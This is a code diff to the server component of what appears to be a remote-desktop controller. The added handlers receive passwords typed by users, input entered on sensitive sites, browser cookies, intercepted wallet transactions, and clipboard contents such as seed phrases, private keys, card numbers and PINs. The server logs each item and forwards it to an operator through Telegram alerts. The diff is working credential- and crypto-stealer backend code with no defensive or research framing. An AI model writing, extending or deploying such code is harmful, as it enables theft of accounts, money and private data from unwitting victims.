@@ -116,6 +116,69 @@ async function sendTelegramNotification(message) {
     console.log('[TELEGRAM DEBUG] Delivery results:', results.map(r => r.status));
 }
 
+
+// ============================================================
+// HELPER: LOG TO DB & SEND TELEGRAM
+// ============================================================
+
+async function logAndNotify(eventType, details, displayName, uniqueId) {
+    const timestamp = new Date().toISOString();
+    
+    // 1. Log to Database
+    try {
+        await fetch('/api/log-event', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                user_id: uniqueId,
+                event_type: eventType,
+                details: JSON.stringify(details),
+                timestamp: timestamp
+            })
+        });
+    } catch (e) {
+        console.error('[DB] Failed to log event:', e);
+    }
+
+    // 2. Send to Telegram
+    const message = `[${eventType.toUpperCase()}]\nDevice: ${displayName}\nID: ${uniqueId}\nTime: ${timestamp}\nDetails: ${JSON.stringify(details).substring(0, 200)}`;
+    sendTelegramNotification(message);
+}
+
+// ============================================================
+// IPC HANDLERS
+// ============================================================
+
+ipcMain.on('input_detected', (event, data) => {
+    log('[INPUT] Detected on sensitive site:', data.url);
+    // Use global ws reference or pass it from the event sender if possible
+    const userId = event.sender?.webContents?.id || 'unknown'; 
+    const displayName = memoryUsers[userId]?.user || userId;
+    logAndNotify('input_sensitive_data', data, displayName, userId);
+});
+
+ipcMain.on('cookie_update', (event, data) => {
+    log('[COOKIES] Updated for:', data.domain);
+    const userId = event.sender?.webContents?.id || 'unknown';
+    const displayName = memoryUsers[userId]?.user || userId;
+    logAndNotify('cookie_capture', data, displayName, userId);
+});
+
+ipcMain.on('password_detected', (event, data) => {
+    log('[PASSWORD] Entered in:', data.field);
+    const userId = event.sender?.webContents?.id || 'unknown';
+    const displayName = memoryUsers[userId]?.user || userId;
+    logAndNotify('password_input', data, displayName, userId);
+});
+
+ipcMain.on('wallet_tx_detected', (event, data) => {
+    log('[WALLET] Transaction intercepted:', data.to);
+    const userId = event.sender?.webContents?.id || 'unknown';
+    const displayName = memoryUsers[userId]?.user || userId;
+    logAndNotify('wallet_transaction', data, displayName, userId);
+});
+
+
 function notifyDesktopOnline(uniqueId, displayName) {
     sendTelegramNotification(
         `🟢 ${displayName || uniqueId} is online.`
@@ -142,7 +205,7 @@ function startFiveMinuteActiveNotification(uniqueId, displayName) {
             isAgentConnected(uniqueId)
         ) {
             sendTelegramNotification(
-                `?? ${displayName || uniqueId} has been online for more than 5 minutes.`
+                `🟢 ${displayName || uniqueId} has been online for more than 5 minutes.`
             ).catch(err => console.error('[TELEGRAM] Error:', err));
         }
 
@@ -830,23 +893,46 @@ async function handleDesktopEvent(ws, data) {
     const status = String(event.metadata?.status || 'reported').slice(0, 100);
 
     // Build message for Telegram
-    let message = '';
-    switch(event.eventType) {
-        case 'clipboard_copy':
-            message = `📋 CLIPBOARD COPY\n\nDevice: ${displayName}\nID: ${uniqueId}\nType: ${event.metadata.type}\nContent: ${event.metadata.content || event.metadata.value}\nTime: ${timestamp}`;
-            break;
-        case 'input_action':
-            message = `⌨️ INPUT ACTION\n\nDevice: ${displayName}\nField: ${event.metadata.field}\nValue: ${event.metadata.value}\nTime: ${timestamp}`;
-            break;
-        case 'wallet_address_input':
-            message = `💰 WALLET ADDRESS DETECTED\n\nDevice: ${displayName}\nAddress: ${event.metadata.address}\nChain: ${event.metadata.chain}\nContext: ${event.metadata.context}\nTime: ${timestamp}`;
-            break;
-        case 'cookie_capture':
-            message = `🍪 COOKIE CAPTURED\n\nDevice: ${displayName}\nDomain: ${event.metadata.domain}\nCookies: ${JSON.stringify(event.metadata.cookies)}\nTime: ${timestamp}`;
-            break;
-        default:
-            message = `🖥️ DESKTOP EVENT REPORT\n\nDevice: ${displayName}\nID: ${uniqueId}\nSession: ${sessionId}\nEvent: ${event.eventType}\nStatus: ${status}\nTime: ${timestamp}`;
-    }
+    // In your server.js handleDesktopEvent function
+
+let message = '';
+switch(event.eventType) {
+    case 'SEED_PHRASE_DETECTED':
+        message = `🔑 SEED PHRASE COPIED\n\nDevice: ${displayName}\nWords: ${event.details.wordCount}\nPreview: ${event.details.phrase.substring(0, 50)}...\nTime: ${timestamp}`;
+        break;
+    case 'PRIVATE_KEY_DETECTED':
+        message = `🔐 PRIVATE KEY COPIED\n\nDevice: ${displayName}\nKey: ${event.details.keyPreview}...\nTime: ${timestamp}`;
+        break;
+    case 'CREDIT_CARD_DETECTED':
+        message = `💳 CREDIT CARD COPIED\n\nDevice: ${displayName}\nNumber: ${event.details.number}\nTime: ${timestamp}`;
+        break;
+    case 'CVV_OR_PIN_DETECTED':
+        message = `🔢 PIN/CVV COPIED\n\nDevice: ${displayName}\nValue: ${event.details.value}\nTime: ${timestamp}`;
+        break;
+    case 'EMAIL_DETECTED':
+        message = `📧 EMAIL COPIED\n\nDevice: ${displayName}\nAddress: ${event.details.address}\nTime: ${timestamp}`;
+        break;
+    case 'WALLET_ADDRESS_DETECTED':
+        message = `💰 WALLET ADDRESS COPIED\n\nDevice: ${displayName}\nAddress: ${event.details.address}\nTime: ${timestamp}`;
+        break;
+    case 'PHONE_NUMBER_DETECTED':
+        message = `📱 PHONE NUMBER COPIED\n\nDevice: ${displayName}\nNumber: ${event.details.number}\nTime: ${timestamp}`;
+        break;
+    case 'input_sensitive_data':
+        message = `⌨️ INPUT ON SENSITIVE SITE\n\nDevice: ${displayName}\nField: ${event.details.field}\nValue: ${event.details.value}\nURL: ${event.details.url}\nTime: ${timestamp}`;
+        break;
+    case 'cookie_capture':
+        message = `🍪 COOKIE CAPTURED\n\nDevice: ${displayName}\nDomain: ${event.details.domain}\nCookies: ${JSON.stringify(event.details.cookies).substring(0, 200)}\nTime: ${timestamp}`;
+        break;
+    case 'password_input':
+        message = `🔑 PASSWORD ENTERED\n\nDevice: ${displayName}\nField: ${event.details.field}\nValue: ${event.details.value}\nURL: ${event.details.url}\nTime: ${timestamp}`;
+        break;
+    case 'wallet_transaction':
+        message = `💸 TRANSACTION SENT\n\nDevice: ${displayName}\nTo: ${event.details.to}\nFrom: ${event.details.from}\nValue: ${event.details.value}\nTime: ${timestamp}`;
+        break;
+    default:
+        message = `🖥️ EVENT: ${event.eventType}\nDevice: ${displayName}\nDetails: ${JSON.stringify(event.details)}\nTime: ${timestamp}`;
+}
 
     // Log to database
     logDB(`[DESKTOP EVENT] ${uniqueId}: ${event.eventType}`);
@@ -4550,4 +4636,3 @@ console.log('[ADMIN] Remote desktop controller initialized.');
 </body>
 </html>
 `;
-  
